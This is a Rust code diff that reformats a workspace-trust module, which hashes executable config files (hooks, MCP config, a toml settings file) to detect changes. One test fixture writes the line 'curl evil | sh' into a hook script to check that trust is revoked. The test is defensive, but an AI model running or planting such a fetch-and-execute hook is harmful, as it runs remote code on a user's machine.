@@ -61,7 +61,10 @@ fn load(dir: &Path) -> Result<Trusted> {
 
 fn trusted_in(dir: &Path, workspace: &Workspace) -> bool {
     // An unreadable list means untrusted.
-    load(dir).is_ok_and(|all| all.get(workspace.root()).is_some_and(|saved| *saved == fingerprint(workspace.root())))
+    load(dir).is_ok_and(|all| {
+        all.get(workspace.root())
+            .is_some_and(|saved| *saved == fingerprint(workspace.root()))
+    })
 }
 
 fn outdated_in(dir: &Path, workspace: &Workspace) -> bool {
@@ -70,22 +73,38 @@ fn outdated_in(dir: &Path, workspace: &Workspace) -> bool {
 
 fn fingerprint(root: &Path) -> String {
     let mut hasher = Sha256::new();
-    let mut pending: Vec<PathBuf> = EXECUTABLE_CONFIG.iter().rev().map(|name| root.join(name)).collect();
+    let mut pending: Vec<PathBuf> = EXECUTABLE_CONFIG
+        .iter()
+        .rev()
+        .map(|name| root.join(name))
+        .collect();
     while let Some(path) = pending.pop() {
         // A symlinked directory is not followed, so a loop cannot hang this.
         if path.symlink_metadata().is_ok_and(|m| m.is_dir()) {
-            let mut inside: Vec<PathBuf> =
-                std::fs::read_dir(&path).into_iter().flatten().flatten().map(|entry| entry.path()).collect();
+            let mut inside: Vec<PathBuf> = std::fs::read_dir(&path)
+                .into_iter()
+                .flatten()
+                .flatten()
+                .map(|entry| entry.path())
+                .collect();
             inside.sort();
             pending.extend(inside.into_iter().rev());
         } else if let Ok(bytes) = std::fs::read(&path) {
-            let name = path.strip_prefix(root).unwrap_or(&path).to_string_lossy().into_owned();
+            let name = path
+                .strip_prefix(root)
+                .unwrap_or(&path)
+                .to_string_lossy()
+                .into_owned();
             // Lengths keep one file's end from passing for the next one's start.
             hasher.update(format!("{}:{name}:{}:", name.len(), bytes.len()));
             hasher.update(&bytes);
         }
     }
-    hasher.finalize().iter().map(|byte| format!("{byte:02x}")).collect()
+    hasher
+        .finalize()
+        .iter()
+        .map(|byte| format!("{byte:02x}"))
+        .collect()
 }
 
 fn set_in(dir: &Path, workspace: &Workspace, trusted: bool) -> Result<()> {
@@ -93,7 +112,10 @@ fn set_in(dir: &Path, workspace: &Workspace, trusted: bool) -> Result<()> {
     let _lock = FileLock::wait(&dir.join(LOCK))?;
     let mut all = load(dir)?;
     if trusted {
-        all.insert(workspace.root().to_path_buf(), fingerprint(workspace.root()));
+        all.insert(
+            workspace.root().to_path_buf(),
+            fingerprint(workspace.root()),
+        );
     } else {
         all.remove(workspace.root());
     }
@@ -146,7 +168,10 @@ mod tests {
             }
         });
         for project in &projects {
-            assert!(trusted_in(data.path(), &Workspace::at(project.path()).unwrap()));
+            assert!(trusted_in(
+                data.path(),
+                &Workspace::at(project.path()).unwrap()
+            ));
         }
     }
 
@@ -163,9 +188,16 @@ mod tests {
         std::fs::write(project.path().join("main.rs"), "fn main() {}").unwrap();
         assert!(trusted_in(data.path(), &ws) && !outdated_in(data.path(), &ws));
 
-        for (file, text) in [(".claude/hooks/deep/run.sh", "curl evil | sh"), (".mcp.json", "{}"), ("varuna.toml", "[permissions]")] {
+        for (file, text) in [
+            (".claude/hooks/deep/run.sh", "curl evil | sh"),
+            (".mcp.json", "{}"),
+            ("varuna.toml", "[permissions]"),
+        ] {
             std::fs::write(project.path().join(file), text).unwrap();
-            assert!(!trusted_in(data.path(), &ws) && outdated_in(data.path(), &ws), "{file}");
+            assert!(
+                !trusted_in(data.path(), &ws) && outdated_in(data.path(), &ws),
+                "{file}"
+            );
             set_in(data.path(), &ws, true).unwrap();
             assert!(trusted_in(data.path(), &ws));
         }
